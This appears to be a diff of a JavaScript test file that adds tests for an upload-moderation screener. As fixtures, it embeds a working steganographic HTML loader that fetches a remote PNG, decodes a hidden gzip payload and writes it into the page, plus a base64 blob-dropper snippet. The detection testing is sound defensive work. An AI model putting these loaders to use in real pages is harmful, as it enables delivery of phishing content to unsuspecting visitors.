@@ -3,6 +3,7 @@ import { diffLines, buildDiffRows, buildPatch } from "../src/ui/tools/diff.js";
 import { parseCron, describeCron, nextRuns, hasOrRule } from "../src/ui/tools/cron.js";
 import { detectDelimiter, parseCsv, csvToJson, jsonToCsv } from "../src/ui/tools/csv.js";
 import { parseCidr, ipInCidr, splitCidr, buildSnippets } from "../src/ui/tools/subnet.js";
+import { screenUpload } from "../src/moderation.js";
 import { isValidToolEvent } from "../src/handlers/tool-events.js";
 import { normalizePath } from "../src/handlers/traffic.js";
 
@@ -232,5 +233,33 @@ describe("CIDR / subnet workbench", () => {
 		expect(snippets.nginx).toBe("allow 192.168.1.0/24;");
 		expect(snippets.iptables).toContain("iptables -A INPUT -s 192.168.1.0/24 -j ACCEPT");
 		expect(buildSnippets(parseCidr("2001:db8::/32")).iptables).toContain("ip6tables");
+	});
+});
+
+describe("Phishing shell screening", () => {
+	it("flags the steganographic PNG loader as high-confidence auto-hide", () => {
+		const loader = `<html><head><title>Loading...</title></head><body><script>
+			const url = new URLSearchParams(location.search).get('contentUrl') || 'https://x.public.blob.vercel-storage.com/test.png';
+			(async function(){ const res = await fetch(url); const text = new TextDecoder('latin1').decode(await res.arrayBuffer());
+			const match = text.match(/STEGO_START\\n([\\s\\S]*?)\\nSTEGO_END/); const binary = atob(match[1]);
+			const html = await new Response(new Blob([binary]).stream().pipeThrough(new DecompressionStream('gzip'))).text();
+			document.open(); document.write(html); document.close(); })();
+		</script></body></html>`;
+		const screen = screenUpload({ html: loader, filename: 'go3ml.html' });
+		expect(screen.suspicious).toBe(true);
+		expect(screen.score).toBe(10);
+		expect(screen.reason).toMatch(/steganographic/i);
+	});
+
+	it("flags a base64 blob dropper at auto-hide confidence", () => {
+		const html = `<script>const b=atob("${"QUJD".repeat(1200)}"); const u=URL.createObjectURL(new Blob([b])); a.click();</script>`;
+		const screen = screenUpload({ html, filename: "index.html" });
+		expect(screen.suspicious).toBe(true);
+		expect(screen.score).toBe(10);
+		expect(screen.reason).toMatch(/blob/i);
+	});
+
+	it("does not flag ordinary pages", () => {
+		expect(screenUpload({ html: "<h1>Hello</h1><script>fetch('/api/data')</script>", filename: "index.html" }).suspicious).toBe(false);
 	});
 });
